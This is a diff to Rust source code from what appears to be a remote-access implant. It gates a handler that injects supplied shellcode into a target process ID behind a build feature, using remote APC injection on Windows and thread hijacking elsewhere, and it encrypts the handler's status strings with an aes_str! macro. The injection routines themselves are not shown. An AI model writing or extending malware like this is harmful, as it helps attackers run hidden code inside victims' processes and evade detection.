@@ -2,6 +2,7 @@
 
 use base64::{Engine as _, engine::general_purpose::STANDARD as BASE64};
 
+#[cfg(feature = "dep-injection")]
 use crate::agent::injection;
 use crate::agent::migrate;
 use crate::strcrypt_rt;
@@ -26,10 +27,20 @@ pub async fn handle_injection(cmd: String) -> (String, String, i32) {
     // the release profile sets panic="abort", so it can never catch - a
     // panic in a debug build surfaces as a JoinError instead.)
     let task_result = tokio::task::spawn_blocking(move || {
-        #[cfg(target_os = "windows")]
+        // the injection backends are compiled out of
+        // skeleton builds; the command answers with DEP_MISSING instead.
+        #[cfg(all(target_os = "windows", feature = "dep-injection"))]
         { injection::inject_remote_apc(pid, &shellcode) }
-        #[cfg(not(target_os = "windows"))]
+        #[cfg(all(not(target_os = "windows"), feature = "dep-injection"))]
         { injection::inject_remote_hijack(pid, &shellcode) }
+        #[cfg(not(feature = "dep-injection"))]
+        {
+            let _ = (pid, &shellcode);
+            Err::<String, String>(crate::agent::scripting::depstub::dep_missing_error(
+                crate::agent::scripting::depstub::DEP_INJECTIONPACK,
+                "proc:inject",
+            ))
+        }
     }).await;
     match task_result {
         Ok(Ok(_))  => (format!("{} {} {} {}", aes_str!("Success: Injected"), code_len, aes_str!("bytes into PID"), pid), String::new(), 0),
